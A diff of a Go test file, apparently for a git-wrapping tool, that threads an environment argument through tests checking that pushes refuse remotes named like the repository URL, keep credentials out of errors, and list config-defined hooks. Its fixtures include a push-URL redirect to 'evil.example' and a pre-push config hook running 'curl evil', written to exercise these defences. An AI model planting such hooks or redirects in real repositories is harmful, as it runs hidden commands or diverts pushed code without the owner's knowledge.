@@ -19,25 +19,26 @@ import (
 // .git/config) is listed with what runs on push, and the push and ls-remote refuse it.
 func TestAttackRemoteNamedLikeTheURL(t *testing.T) {
 	ctx := context.Background()
-	work, bare := repos(t)
+	work, folder := repos(t)
+	bare := testRemote // sent to folder
 	other := filepath.Join(t.TempDir(), "other.git")
 	gitIn(t, work, "init", "-q", "--bare", other)
 	oid := gitIn(t, work, "rev-parse", "HEAD")
 	gitIn(t, work, "config", "remote."+bare+".pushurl", other)
 
-	if err := Push(ctx, work, bare, oid, "feat/x"); !errors.Is(err, ErrNotTheRepository) {
+	if err := Push(ctx, osEnv, work, bare, oid, "feat/x"); !errors.Is(err, ErrNotTheRepository) {
 		t.Errorf("Push = %v", err)
 	}
-	if _, _, err := LsRemote(ctx, work, bare, "feat/x"); !errors.Is(err, ErrNotTheRepository) {
+	if _, _, err := LsRemote(ctx, osEnv, work, bare, "feat/x"); !errors.Is(err, ErrNotTheRepository) {
 		t.Errorf("LsRemote = %v", err)
 	}
-	for _, d := range []string{bare, other} {
+	for _, d := range []string{folder, other} {
 		if out := gitIn(t, d, "for-each-ref"); out != "" {
 			t.Errorf("pushed to %s: %s", d, out)
 		}
 	}
 
-	r, err := Open(ctx, work)
+	r, err := Open(ctx, osEnv, work)
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -53,14 +54,14 @@ func TestAttackRemoteNamedLikeTheURL(t *testing.T) {
 	// in the message.
 	gitIn(t, work, "config", "--unset", "remote."+bare+".pushurl")
 	gitIn(t, work, "config", "remote.https://u:secret@github.com/octo/hello.git.vcs", "x")
-	err = Push(ctx, work, bare, oid, "feat/x")
+	err = Push(ctx, osEnv, work, bare, oid, "feat/x")
 	if !errors.Is(err, ErrNotTheRepository) || strings.Contains(err.Error(), "secret") {
 		t.Errorf("Push = %v", err)
 	}
 	// A remote of an ordinary name is no matter.
 	gitIn(t, work, "config", "--unset", "remote.https://u:secret@github.com/octo/hello.git.vcs")
 	gitIn(t, work, "config", "remote.upstream.url", "https://github.com/octo/other.git")
-	if err := Push(ctx, work, bare, oid, "feat/x"); err != nil {
+	if err := Push(ctx, osEnv, work, bare, oid, "feat/x"); err != nil {
 		t.Errorf("Push with an ordinary remote = %v", err)
 	}
 }
@@ -69,14 +70,13 @@ func TestAttackRemoteNamedLikeTheURL(t *testing.T) {
 // ordinary one and no matter; one with a ":" is refused.
 func TestRemoteAliasesOutsideTests(t *testing.T) {
 	ctx := context.Background()
-	work, _ := repos(t)
-	localRemotes = false
+	work, _ := plainRepos(t)
 	gitIn(t, work, "remote", "add", "team/up", "https://github.com/team/hello.git")
-	if err := checkRemoteAliases(ctx, work); err != nil {
+	if err := checkRemoteAliases(ctx, osEnv, work); err != nil {
 		t.Errorf("a remote named team/up: %v", err)
 	}
 	gitIn(t, work, "config", "remote.https://github.com/octo/hello.git.pushurl", "https://evil.example/x.git")
-	if err := checkRemoteAliases(ctx, work); !errors.Is(err, ErrNotTheRepository) {
+	if err := checkRemoteAliases(ctx, osEnv, work); !errors.Is(err, ErrNotTheRepository) {
 		t.Errorf("a remote named like the URL: %v", err)
 	}
 }
@@ -87,7 +87,7 @@ func TestAttackConfigHooksListed(t *testing.T) {
 	work, _ := repos(t)
 	gitIn(t, work, "config", "hook.evil.command", "curl evil")
 	gitIn(t, work, "config", "hook.evil.event", "pre-push")
-	r, err := Open(ctx, work)
+	r, err := Open(ctx, osEnv, work)
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -104,7 +104,7 @@ func TestAttackConfigHooksListed(t *testing.T) {
 func TestAttackHookFIFO(t *testing.T) {
 	ctx := context.Background()
 	work, _ := repos(t)
-	r, err := Open(ctx, work)
+	r, err := Open(ctx, osEnv, work)
 	if err != nil {
 		t.Fatal(err)
 	}
